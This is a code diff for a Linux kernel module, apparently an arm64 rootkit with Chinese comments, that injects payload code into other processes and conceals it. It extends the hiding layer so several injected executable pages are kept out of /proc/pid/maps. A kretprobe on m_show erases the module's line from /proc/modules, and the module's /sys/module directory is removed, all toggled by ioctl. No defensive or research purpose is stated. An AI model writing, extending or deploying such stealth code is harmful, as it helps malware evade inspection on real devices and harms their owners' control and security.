@@ -32,6 +32,7 @@
 #include <linux/mman.h>
 #include <linux/ptrace.h>
 #include <asm/ptrace.h>
+#include <linux/kobject.h>
 
 /* 云端会在仓库根生成 payload_blob.h（payload.bin 的 C 数组） */
 #if defined(__has_include)
@@ -63,6 +64,10 @@ static void fsd_collect_in_target(void);
 static bool fsd_track_is(int pid, int fd);
 static int fsd_ksym_install(void);
 static void fsd_ksym_remove(void);
+static int fsd_sysfs_hide(int on);
+static int fsd_mod_install(void);
+static void fsd_mod_remove(void);
+static unsigned long fsd_mod_hits(void);
 
 /* 隐藏层统计（ioctl FSD_CMD_HIDESTAT 读） */
 static unsigned long entered;
@@ -92,23 +97,80 @@ static bool ksym_armed;
 #define FSD_CMD_KSYMARM  12 /* 装 kallsyms 模块名抹除 */
 #define FSD_CMD_KSYMHITS 13 /* 抹除命中计数 */
 #define FSD_CMD_KSYMOFF  14 /* 卸掉 kallsyms 抹除 kretprobe */
+#define FSD_CMD_SYSFS    15 /* arg=1 卸掉 /sys/module/<name> 目录，0 重建 */
+#define FSD_CMD_MODHIDE  16 /* 装 /proc/modules 行过滤 kretprobe（m_show） */
+#define FSD_CMD_MODHITS  17 /* 读 /proc/modules 过滤命中数 */
+#define FSD_CMD_MODHOFF  18 /* 卸掉 /proc/modules 过滤 */
+#define FSD_CMD_HIDEPGS  19 /* 读已登记的隐藏页组数 / 被挤掉组数 */
 
-/* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
-static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
-static unsigned long hide_page_end;  /* 页尾 */
-static bool hide_page_on;            /* 是否隐藏这个页 */
+/* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ----
+ *
+ * 多进程修正（本机实测的缺陷）：早先 hide_page / hide_page_end 是**单组全局
+ * 变量**，注入新目标会覆盖旧目标，导致前一个进程的 RWX 页重新暴露
+ * （实测：注入春秋后，分身 60* 行又从 0 回到 1）。
+ * 改成小数组 + 环形替换：保留最近 FSD_MAX_HIDE 组 start/end，遍历匹配。
+ */
+#define FSD_MAX_HIDE 8
+
+struct fsd_hide_ent {
+	unsigned long start;
+	unsigned long end;
+};
+
+static struct fsd_hide_ent hide_pages[FSD_MAX_HIDE];
+static int hide_cnt;      /* 已占用槽数 */
+static int hide_next;     /* 环形写指针 */
+static unsigned long hide_dropped;  /* 因表满被挤掉的组数 */
+
+static int fsd_hide_page_count(void)
+{
+	return hide_cnt;
+}
 
 static void fsd_mark_hidden_page(unsigned long base, unsigned long len)
 {
+	unsigned long end;
+	int i;
+
 	/*
 	 * vm_end 必须页对齐：vma 的 vm_start/vm_end 都是页粒度，
 	 * 而 payload 长度是 168 字节。早先直接把 base+len 当 end，
 	 * 导致 entry_handler 里 end 永远不相等，过滤从未生效
 	 * （真机实测：HIDE PAGE SET 60f9f04000-60f9f040a8，但 vma 是 60f9f05000）。
 	 */
-	hide_page = base;
-	hide_page_end = (base + len + 0xfffUL) & ~0xfffUL;
-	hide_page_on = true;
+	end = (base + len + 0xfffUL) & ~0xfffUL;
+	if (!base || end <= base)
+		return;
+
+	/* 同一页重复登记：只更新 end，不占新槽 */
+	for (i = 0; i < hide_cnt; i++) {
+		if (hide_pages[i].start == base) {
+			hide_pages[i].end = end;
+			return;
+		}
+	}
+
+	if (hide_cnt < FSD_MAX_HIDE) {
+		i = hide_cnt++;
+	} else {
+		/* 环形替换最旧的一组：至少要保证「最新注入的那个进程」是隐藏的 */
+		i = hide_next;
+		hide_next = (hide_next + 1) % FSD_MAX_HIDE;
+		hide_dropped++;
+	}
+	hide_pages[i].start = base;
+	hide_pages[i].end = end;
+}
+
+/* vma[start,end) 是否命中任一被隐藏的页 */
+static bool fsd_page_hidden(unsigned long start, unsigned long end)
+{
+	int i;
+
+	for (i = 0; i < hide_cnt; i++)
+		if (hide_pages[i].start == start && hide_pages[i].end == end)
+			return true;
+	return false;
 }
 
 /*
@@ -227,6 +289,17 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_KSYMOFF:
 		fsd_ksym_remove();
 		return 0;
+	case FSD_CMD_SYSFS:
+		return fsd_sysfs_hide((int)arg);
+	case FSD_CMD_MODHIDE:
+		return fsd_mod_install();
+	case FSD_CMD_MODHITS:
+		return (int)(fsd_mod_hits() & 0x7fffffff);
+	case FSD_CMD_MODHOFF:
+		fsd_mod_remove();
+		return 0;
+	case FSD_CMD_HIDEPGS:
+		return (int)((hide_cnt & 0xff) | ((hide_dropped & 0xff) << 8));
 	case FSD_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
 		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
@@ -417,8 +490,10 @@ static int fsd_read_result(void)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, fsd_result_slots[i]);
 
 	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
-	pr_info("%s: HIDE PAGE SET %lx-%lx on=%d\n",
-		TAG, hide_page, hide_page_end, hide_page_on);
+	pr_info("%s: HIDE PAGE SET %lx (+%lu) pages=%d dropped=%lu\n",
+		TAG, fsd_exec_addr,
+		(fsd_exec_addr + FSD_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
+		hide_cnt, hide_dropped);
 	fsd_exec_pending = false;
 	fsd_result_ready = false;
 	return 0;
@@ -489,16 +564,15 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 
 	if (probe_shows < 3) {
 		probe_shows++;
-		pr_info("%s: probe_in comm=%s pid=%d start=%lx end=%lx flags=%lx hi_on=%d want=%lx-%lx\n",
+		pr_info("%s: probe_in comm=%s pid=%d start=%lx end=%lx flags=%lx npages=%d\n",
 			TAG, current->comm, current->pid,
 			*(unsigned long *)vma, *(unsigned long *)(vma + 8), flags,
-			hide_page_on, hide_page, hide_page_end);
+			hide_cnt);
 	}
 
-	if (!hide_page_on)
+	if (!hide_cnt)
 		return 1;
-	if (*(unsigned long *)vma != hide_page ||
-	    *(unsigned long *)(vma + 8) != hide_page_end)
+	if (!fsd_page_hidden(*(unsigned long *)vma, *(unsigned long *)(vma + 8)))
 		return 1;
 
 	mapped_hits++;
@@ -618,8 +692,8 @@ static int fsd_hide_install(void)
 	else
 		pr_info("%s: ref kretprobe on __arm64_sys_getpid ok\n", TAG);
 	hide_armed = true;
-	pr_info("%s: hide armed, page=%lx-%lx on=%d seq_count_off=%lx\n",
-		TAG, hide_page, hide_page_end, hide_page_on, SEQ_COUNT_OFF);
+	pr_info("%s: hide armed, npages=%d seq_count_off=%lx\n",
+		TAG, hide_cnt, SEQ_COUNT_OFF);
 	return 0;
 }
 
@@ -774,6 +848,159 @@ static int fsd_report_delivered(void)
 	return g_priv_delivered;
 }
 
+/*
+ * ================== /proc/modules 行过滤 ==================
+ *
+ * fs/proc/modules.c 的 m_show(struct seq_file *m, void *p) 负责拼每一行：
+ *     seq_printf(m, "%s %u", mod->name, mod->core_layout.size);
+ * 机制与 maps 完全一致：seq_read_iter() 里 m->op->show() 返回后，若
+ * m->count 仍是本次调用前的值，就 p = next() 跳过，一个字节都不写。
+ * 所以在 m_show 返回点把 count 退回「本次写入起点」，整行消失。
+ *
+ * 挂点选择（本机 kallsyms 实测）：m_show @ ffffffdf3a4ac740，紧邻
+ * modules_open / find_module，属 fs/proc/modules.c 那一组；另有
+ * m_show.15654 在 seq_file.c 旁边（别的文件），不要挂错。
+ *
+ * 判定不看 struct module 布局：entry 记 (m, count_at_entry)，ret 里比较
+ * seq_file.buf[from..] 是否以本模块名开头且紧跟空格。模块名换掉也有效。
+ */
+static bool modhide_on;
+static unsigned long mod_entered;
+static unsigned long mod_hidden;
+
+static int fsd_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long m = regs->regs[0];
+	unsigned long *slot = (unsigned long *)ri->data;
+
+	slot[0] = 0;
+	slot[1] = 0;
+	mod_entered++;
+	if (!modhide_on || !m)
+		return 1;
+
+	slot[0] = m;
+	slot[1] = *(unsigned long *)(m + SEQ_COUNT_OFF);   /* 本次写入起点 */
+	return 0;
+}
+
+static int fsd_kr_mod_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long *slot = (unsigned long *)ri->data;
+	unsigned long m = slot[0], from = slot[1], cnt;
+	const char *nm = THIS_MODULE->name;
+	char *buf;
+	int n = 0;
+
+	(void)regs;
+	slot[0] = 0;
+	if (!m)
+		return 0;
+
+	cnt = *(unsigned long *)(m + SEQ_COUNT_OFF);
+	if (cnt <= from || cnt > (1UL << 20))
+		return 0;
+
+	while (nm[n])
+		n++;
+	if (!n || from + (unsigned long)n >= cnt)
+		return 0;
+
+	buf = (char *)m;   /* struct seq_file: buf 在偏移 0 */
+	if (memcmp(buf + from, nm, n) != 0 || buf[from + n] != ' ')
+		return 0;
+
+	*(unsigned long *)(m + SEQ_COUNT_OFF) = from;   /* 整行撤回 */
+	mod_hidden++;
+	return 0;
+}
+
+static struct kretprobe kr_mod = {
+	.kp = { .symbol_name = "m_show" },
+	.entry_handler = NULL,
+	.handler = NULL,
+	.maxactive = 64,
+	.data_size = 16,
+};
+
+static unsigned long fsd_mod_hits(void)
+{
+	return mod_hidden;
+}
+
+static int fsd_mod_install(void)
+{
+	int ret;
+
+	if (modhide_on)
+		return 0;
+
+	kr_mod.entry_handler = fsd_kr_mod_pre;
+	kr_mod.handler = fsd_kr_mod_ret;
+	ret = register_kretprobe(&kr_mod);
+	if (ret) {
+		pr_err("%s: kretprobe m_show %d (give up)\n", TAG, ret);
+		kr_mod.entry_handler = NULL;
+		kr_mod.handler = NULL;
+		return ret;
+	}
+	modhide_on = true;
+	pr_info("%s: /proc/modules filter armed on m_show (addr=%px)\n",
+		TAG, (void *)kr_mod.kp.addr);
+	return 0;
+}
+
+static void fsd_mod_remove(void)
+{
+	if (!modhide_on)
+		return;
+	unregister_kretprobe(&kr_mod);
+	kr_mod.entry_handler = NULL;
+	kr_mod.handler = NULL;
+	modhide_on = false;
+	pr_info("%s: /proc/modules filter removed (entered=%lu hidden=%lu)\n",
+		TAG, mod_entered, mod_hidden);
+}
+
+/*
+ * ================== /sys/module/<name> ==================
+ *
+ * /sys/module/fsdkmod 是 module 的 kobject（THIS_MODULE->mkobj.kobj）在
+ * sysfs 里的目录项，与 modules 链表、kallsyms 是三条独立路径——摘链管不到它。
+ *
+ * 走 kobject_del：把目录从 sysfs 摘掉（kernfs 节点递归移除，含 holders /
+ * parameters / sections 等子项）。kobject_del 幂等：内部 sysfs_remove_dir()
+ * 对 kobj->sd == NULL 直接返回，所以模块正常卸载时 mod_sysfs_teardown 再调
+ * 一次也安全，不会二次释放。
+ *
+ * 恢复用 kobject_add（parent 仍是 module_kset，名字取 THIS_MODULE->name）。
+ * 恢复失败不算致命——卸载路径不依赖这个目录存在。
+ */
+static bool sysfs_hidden;
+
+static int fsd_sysfs_hide(int on)
+{
+	struct kobject *kobj = &THIS_MODULE->mkobj.kobj;
+	int ret;
+
+	if (on) {
+		if (sysfs_hidden)
+			return 0;
+		kobject_del(kobj);
+		sysfs_hidden = true;
+		pr_info("%s: sysfs dir removed (name=%s)\n", TAG, THIS_MODULE->name);
+		return 0;
+	}
+
+	if (!sysfs_hidden)
+		return 0;
+	ret = kobject_add(kobj, kobj->parent, "%s", THIS_MODULE->name);
+	pr_info("%s: sysfs dir re-add ret=%d\n", TAG, ret);
+	if (!ret)
+		sysfs_hidden = false;
+	return ret;
+}
+
 static int fsd_queue_work(struct task_struct *t)
 {
 	struct fsd_work *w;
@@ -925,7 +1152,8 @@ static int __init fsd_init(void)
 {
 	int fd;
 
-	pr_info("%s: ---- v2 build ----\n", TAG);
+	pr_info("%s: ---- v3 build (multi-page hide + modules/sysfs filters) ----\n", TAG);
+	pr_info("%s: module name = %s\n", TAG, THIS_MODULE->name);
 	pr_info("%s: version = %d.%d.%d this_module=%px\n", TAG,
 		(LINUX_VERSION_CODE >> 16) & 0xff,
 		(LINUX_VERSION_CODE >> 8) & 0xff,
@@ -945,6 +1173,7 @@ static int __init fsd_init(void)
 static void __exit fsd_exit(void)
 {
 	/* 必须先拆所有 kprobe/kretprobe，再回链，否则卸载时钩子会指向已释放代码 */
+	fsd_mod_remove();
 	fsd_ksym_remove();
 	unregister_kretprobe(&kr_ref);
 	kr_ref.entry_handler = NULL;
